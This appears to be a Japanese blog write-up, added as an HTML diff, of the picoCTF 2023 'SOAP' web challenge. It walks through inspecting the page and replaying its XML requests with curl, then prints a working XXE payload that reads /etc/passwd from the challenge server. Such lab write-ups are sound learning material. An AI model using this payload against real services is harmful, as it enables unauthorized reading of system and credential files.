@@ -1,0 +1,219 @@
+<!DOCTYPE html>
+<html lang="ja">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <meta name="description" content="WriteUp: picoCTF 2023 - SOAP" />
+  <meta name="keywords" content="picoCTF, writeup, SOAP, 2023, CTF, セキュリティ">
+  <meta n人のe="author" content="ROY OZAKI">
+  <title>WriteUp: picoCTF 2023 - SOAP</title>
+  <!-- OGP (Open Graph Protocol) for X/Twitter etc -->
+  <meta property="og:title" content="WriteUp: picoCTF 2023 - SOAP" />
+  <meta property="og:description" content="Medium, Web Exploitation, XXE" />
+  <meta property="og:image" content="https://tech.royozaki.net/tech/jp/picoctf_soap_top.png" />
+  <meta property="og:url" content="https://tech.royozaki.net/tech/jp/writeup_picoctf_SOAP.html" />
+  <meta property="og:type" content="article" />
+  <meta name="twitter:card" content="summary_large_image" />
+  <!-- Google's supporting meta tags below -->
+  <meta name="description" content="WriteUp: picoCTF 2023 - SOAP" />
+  <meta name="robots" content="max-snippet:-1, max-image-preview:large, max-video-preview:-1" />
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <!-- Google Adsense -->
+  <script async src="https://pagead2.googlesyndication.com/pagead/js/adsbygoogle.js?client=ca-pub-6593327951155350" crossorigin="anonymous"></script>
+  <!-- Google tag (gtag.js) -->
+  <script async src="https://www.googletagmanager.com/gtag/js?id=G-TKS9L511D0"></script>
+  <script>
+        window.dataLayer = window.dataLayer || [];
+            function gtag(){dataLayer.push(arguments);}
+        gtag('js', new Date());
+
+        gtag('confiTKS9L511D0');
+  </script>
+  <style>
+    body {
+      font-family: 'Consolas', 'Segoe UI', monospace;
+      background-color: #0f111a;
+      color: #e0e0e0;
+      margin: 0;
+      padding: 0;
+    }
+
+    header {
+      margin-bottom: 2rem;
+    }
+
+    .header-image {
+      width: 100%;
+     max-width: 1200px;
+      height: auto;
+      max-height: 400px;
+      display: block;
+      margin: 0 auto;
+      object-fit: contain;
+    }
+
+    main {
+      max-width: 880px;
+      margin: 0 auto;
+      padding: 2rem;
+      background-color: #1a1c29;
+      border-left: 6px solid #ff9900;
+      box-shadow: 0 0 20px rgba(255, 153, 0, 0.2);
+    }
+
+    h1, h2 {
+      color: #ff9900;
+    }
+
+    h1 {
+      font-size: 1.8em;
+      margin-top: 0;
+    }
+
+    h2 {
+      margin-top: 2rem;
+      font-size: 1.4em;
+      border-bottom: 1px dashed #ff9900;
+      padding-bottom: 0.2em;
+    }
+
+    p, ul {
+      font-size: 1em;
+      line-height: 1.8;
+    }
+
+    ul {
+      padding-left: 1.5em;
+    }
+
+    table {
+      width: 100%;
+      border-collapse: collapse;
+      margin-top: 1rem;
+      background-color: #13141f;
+    }
+
+    th, td {
+      border: 1px solid #ff9900;
+      padding: 0.75em;
+    }
+
+    th {
+      background-color: #ff9900;
+      color: #000;
+    }
+
+    code, pre {
+      background: #111318;
+      color: #ff9900;
+      padding: 1em;
+      border-radius: 5px;
+      display: block;
+      overflow-x: auto;
+      font-size: 0.95em;
+      margin-top: 1em;
+    }
+
+    .note {
+      background-color: #20252e;
+      border-left: 5px solid #ffeb3b;
+      padding: 1em;
+      margin: 1.5em 0;
+      color: #fff9c4;
+    }
+  </style>
+</head>
+<body>
+  <header>
+    <img src="./picoctf_soap_top.png" alt="picoCTF 2023 - SOAP" class="header-image" />
+  </header>
+  <main>
+    <h1>WriteUp: picoCTF 2023 - SOAP</h1>
+
+    <h2>はじめに</h2>
+    <p>こんにちは。CTF初心者のロイといいます。<br>
+    今回はpicoCTFのSOAP（Medium, Web Exploitation）を解いたので、WriteUpを残しておきます。<br>
+    解法だけでなく、なるべく思考の過程を残したいと思っていますので、ご参考になれば幸いです。</p>
+
+    <h2>問題概要</h2>
+    <p>Descriptionによると「セキュリティ評価ができずデプロイされてしまったwebプロジェクトがあります。/etc/passwdを読むことができるかな？」といった感じです。</p>
+    <p>challenge instanceを立ち上げて、リンクをブラウザで開いてみると、こんな感じです。<br>
+    <img src="./picoctf_soap.png" alt="picoCTF SOAP" class="header-image" /></p>
+    <p>ここからどうやって/etc/passwdを読み取るのか、考えていきます！</p>
+
+    <h2>まずは画面をしらみつぶし</h2>
+    <p>最初は、とっつき易い画面から見ていきます。<br>
+      といっても、押せるところはDetailsボタンくらいしかないので、押してみます。</p>
+    <p>すると、以下のような画面が表示されました。</p> 
+    <img src="./picoctf_soap_details.png" alt="picoCTF SOAP Details" class="header-image" /></p>
+    <p>Special Info::::の後にテキストが表示されています。<br>
+      他のDetailsボタンを押すと、別のテキストが表示されます。</p>
+    <p>画面を操作して得られる情報はこれくらいでした。</p>
+
+    <h2>ブラウザの開発者ツールでみる</h2>
+    <p>次に、ブラウザの開発者ツールを使って、HTMLやJavaScript等を確認してみます。</p>
+    <p>まずは、HTMLを確認してみます。<br>
+    すると、以下のようなHTML要素が見つかりました。</p>
+    <pre><code>&lt;span id="detailsResult"&gt;&lt;strong&gt;Special Info::::&lt;/strong&gt; University in Kigali, Rwanda offereing MSECE, MSIT and MS EAI&lt;/span&gt;</code></pre>
+    <p>この要素は、先ほど画面で見たDetailsボタンを押したときに表示される内容です。</p>
+    <p>次に、JavaScriptを確認してみます。（Sourcesタブから）<br>
+    jsのdetailsCheck.jsとxmlDetailsCheckPayload.jsを見てみると、以下のようなことをしているとわかります。</p>
+    <pre>detailFormというHTMLタグでsubmitが実行されたら、checkDetails関数が呼び出される。<br>
+checkDetails関数は、payload関数で組み立てたxmlをリクエストbodyとして/dataへPOSTする。<br>
+そのレスポンスは、detailsResultというHTML要素に格納される。</pre>
+    <p>このことから、/dataにxmlデータをPOSTすることで、何らかのレスポンスが得られることがわかりました。</p>
+    <p>では、実際にどのようなxmlを送っているのか確認します。</p>
+    <p>開発者ツールのNetworkタブを開いた状態で、画面のDetailsボタンを押すと、data（下画像）が確認できます。</p>
+    <img src="./picoctf_soap_network.png" alt="picoCTF SOAP Network" class="header-image" /></p>
+    <p>dataを選択し、Payloadタブを選択するとRequestPayload（xml）が確認できます。</p> 
+
+    <h2>自身の環境からも試してみる</h2>
+    <p>では、確認したxmlデータを使って自身のターミナルからレスポンスが得られるか試してみます。</p>
+    <p>curlコマンドを使って、/dataにxmlをPOSTで送ります。</p>
+    <pre><code>
+      $ curl -v -X POST http://saturn.picoctf.net:62564/data -H "Content-Type: application/xml" \
+      -d '&lt;?xml version="1.0" encoding="UTF-8"?&gt;&lt;data&gt;&lt;ID&gt;1&lt;/ID&gt;&lt;/data&gt;'
+    </code></pre>
+
+    <p>すると、以下のようなレスポンスが返ってきました。</p>
+    <pre><code>
+      &lt;strong&gt;Special Info::::&lt;/strong&gt; University in Kigali, Rwanda offereing MSECE, MSIT and MS EAI</code></pre>
+    <p>このレスポンスは、先ほど画面で見た内容と同じですね。</p>
+    <p>次は、どうやって/etc/passwdをみるかを考えていきたいと思います。</p>
+    
+    <h2>ヒントのXML external entity Injectionとは？</h2>
+    <p>問題のヒントに「XML external entity Injection」という文字がありましたね。<br>
+    それについて、調べてみます。</p>
+    <p>XMLエンティティとは、データのプレースホルダでテキストや文書を埋め込むことができるそうです。<br>
+    そして、外部のドキュメントを参照するものを、外部エンティティと呼ぶそうです。</p>
+    <p>つまり、/etc/passwdも外部エンティティとして埋め込むことができるかもしれません。</p>
+
+    <p>外部エンティティを取り込むxmlの書き方は下記の通りです。（例としてcontent.txtを取り込み）</cotent></p>
+    <pre><code>
+      &lt;?xml version="1.0" encoding="UTF-8"?&gt;
+      &lt;!DOCTYPE data [&lt;!ENTITY xxe SYSTEM "content.txt"&gt;]&gt;
+      &lt;data&gt;
+          &lt;ID&gt;&xxe;&lt;/ID&gt;
+      &lt;/data&gt;
+      </code></pre>
+    <p>ここまで来たら、あとは/etc/passwdにしてcurlを投げるだけですね。</p>
+
+    <h2>最後の一撃</h2>
+    <p>では、実際にcurlを投げてみます。</p>
+    <pre><code>
+      $ curl -v -X POST http://saturn.picoctf.net:62564/data -H "Content-Type: application/xml" \
+      -d '&lt;?xml version="1.0" encoding="UTF-8"?&gt;&lt;!DOCTYPE data [&lt;!ENTITY xxe SYSTEM "/etc/passwd"&gt;]&gt;&lt;data&gt;&lt;ID&gt;&xxe;&lt;/ID&gt;&lt;/data&gt;'
+    </code></pre>
+    <p>すると、以下画像のようなレスポンスが返ってきました。</p>
+    <img src="./picoctf_soap_flag.png" alt="picoCTF SOAP Flag" class="header-image" /></p>
+    <p>flagが表示されました！<br>
+
+  </main>
+  <div>
+    <div class="site-title"><a href="https://tech.royozaki.net/tech/jp/" rel="home">TECH BLOG BY OZAKI</a></div>
+  </div>
+  <footer>
+    <p>&copy; 2025 ROY OZAKI. All rights reserved.</p>
+  </footer>
+</body>
+</html>
